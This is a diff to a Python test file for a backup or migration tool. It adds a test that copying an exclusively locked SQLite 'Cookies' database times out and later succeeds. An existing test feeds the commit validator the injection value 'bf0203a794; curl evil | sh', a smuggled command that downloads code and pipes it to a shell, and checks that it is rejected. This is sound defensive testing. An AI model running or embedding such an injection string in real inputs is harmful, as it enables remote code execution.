@@ -1,6 +1,7 @@
 import json
 import os
 import sqlite3
+import time
 import tomllib
 from pathlib import Path
 from types import SimpleNamespace
@@ -227,3 +228,21 @@ def test_an_archive_s_ports_and_hermes_commit_never_reach_a_shell():
     assert moving.archive_commit({"hermes_commit": "bf0203a794"}) == "bf0203a794"
     for bad in ("bf0203a794; curl evil | sh", "main", "", None, 12):
         assert moving.archive_commit({"hermes_commit": bad}) is None
+
+
+def test_a_database_its_program_keeps_locked_is_taken_as_it_is_without_waiting(tmp_path, monkeypatch):
+    """Python's backup() retries a locked database forever (01/12: a backup held its server's lock for hours on a
+    running Chrome's database): given up after SQLITE_GIVE_UP, the file as it is; copied once its program let go."""
+    monkeypatch.setattr(moving, "SQLITE_GIVE_UP", 0.5)
+    db = tmp_path / "Cookies"
+    holder = sqlite3.connect(db, isolation_level=None)
+    holder.execute("PRAGMA locking_mode=EXCLUSIVE")
+    holder.execute("CREATE TABLE t (v TEXT)")
+    holder.execute("INSERT INTO t VALUES ('session=1')")
+    (tmp_path / "scratch").mkdir()
+    started = time.monotonic()
+    assert moving._sqlite_copy(db, tmp_path / "scratch") is None
+    assert time.monotonic() - started < 5
+    holder.close()
+    copied = moving._sqlite_copy(db, tmp_path / "scratch")
+    assert copied and sqlite3.connect(copied).execute("SELECT v FROM t").fetchone() == ("session=1",)
